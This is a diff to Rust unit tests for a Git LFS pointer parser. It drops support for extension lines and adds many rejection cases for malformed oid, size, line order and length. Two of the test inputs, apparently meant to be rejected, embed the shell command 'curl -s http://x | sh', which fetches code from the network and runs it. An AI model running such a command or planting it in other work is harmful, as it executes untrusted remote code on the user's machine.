@@ -601,12 +601,6 @@ mod tests {
             "oid sha256:{}\nsize 12345\n",
             oid()
         ))));
-        // Extension lines sort before `oid` and `size`.
-        assert!(is_lfs_pointer(&pointer(&format!(
-            "ext-0-foo sha256:{}\noid sha256:{}\nsize 0\n",
-            oid(),
-            oid()
-        ))));
     }
 
     #[test]
@@ -699,6 +693,79 @@ mod tests {
                 pointer(&format!("oid sha256:{}\nsize 1\next-0-x \u{e9}\n", oid())),
             ),
             (
+                "an extension line before oid (R31)",
+                pointer(&format!(
+                    "ext-0-x curl -s http://x | sh\noid sha256:{}\nsize 1\n",
+                    oid()
+                )),
+            ),
+            (
+                "an extension line as a fourth line (R31)",
+                pointer(&format!(
+                    "oid sha256:{}\next-0-x curl -s http://x | sh\nsize 1\n",
+                    oid()
+                )),
+            ),
+            (
+                "an extension line after size (R31)",
+                pointer(&format!(
+                    "oid sha256:{}\nsize 1\next-0-x sha256:{}\n",
+                    oid(),
+                    oid()
+                )),
+            ),
+            (
+                "oid with no sha256 prefix",
+                pointer(&format!("oid {}\nsize 1\n", oid())),
+            ),
+            (
+                "oid 63 characters",
+                pointer(&format!("oid sha256:{}\nsize 1\n", &oid()[..63])),
+            ),
+            (
+                "oid 65 characters",
+                pointer(&format!("oid sha256:{}a\nsize 1\n", oid())),
+            ),
+            (
+                "size with a plus sign",
+                pointer(&format!("oid sha256:{}\nsize +1\n", oid())),
+            ),
+            (
+                "size with a space",
+                pointer(&format!("oid sha256:{}\nsize 1 2\n", oid())),
+            ),
+            (
+                "size with a trailing space",
+                pointer(&format!("oid sha256:{}\nsize 1 \n", oid())),
+            ),
+            (
+                "size with leading zeros",
+                pointer(&format!("oid sha256:{}\nsize 007\n", oid())),
+            ),
+            (
+                "size 00",
+                pointer(&format!("oid sha256:{}\nsize 00\n", oid())),
+            ),
+            (
+                "size over u64",
+                pointer(&format!(
+                    "oid sha256:{}\nsize 18446744073709551616\n",
+                    oid()
+                )),
+            ),
+            (
+                "bytes after the last newline",
+                pointer(&format!("oid sha256:{}\nsize 1\n ", oid())),
+            ),
+            (
+                "an empty line at the end",
+                pointer(&format!("oid sha256:{}\nsize 1\n\n", oid())),
+            ),
+            (
+                "keys out of order",
+                pointer(&format!("size 1\noid sha256:{}\n", oid())),
+            ),
+            (
                 "another spec url",
                 format!(
                     "version https://git-lfs.github.com/spec/v2\noid sha256:{}\nsize 1\n",
@@ -718,13 +785,25 @@ mod tests {
 
     #[test]
     fn a_pointer_is_under_1_kib() {
-        let ext = |n: usize| format!("ext-0-{} sha256:{}\n", "x".repeat(n), oid());
-        let tail = format!("oid sha256:{}\nsize 1\n", oid());
-        let fits = pointer(&format!("{}{tail}", ext(700)));
-        assert!(fits.len() < 1024, "{}", fits.len());
-        assert!(is_lfs_pointer(&fits));
-        let big = pointer(&format!("{}{tail}", ext(1000)));
+        // The canonical pointer is far below the bound. Text that begins like
+        // a pointer and runs to 1 KiB is not one, with or without extra lines.
+        let canonical = pointer(&format!("oid sha256:{}\nsize 1\n", oid()));
+        assert!(canonical.len() < 1024, "{}", canonical.len());
+        assert!(is_lfs_pointer(&canonical));
+        let mut big = canonical;
+        big.extend(std::iter::repeat_n(b'x', 1024));
+        big.push(b'\n');
         assert!(big.len() > 1024);
         assert!(!is_lfs_pointer(&big));
+    }
+
+    #[test]
+    fn the_canonical_pointer_is_one_with_the_edge_sizes() {
+        for size in ["0", "7", "10", "18446744073709551615"] {
+            assert!(
+                is_lfs_pointer(&pointer(&format!("oid sha256:{}\nsize {size}\n", oid()))),
+                "{size}"
+            );
+        }
     }
 }
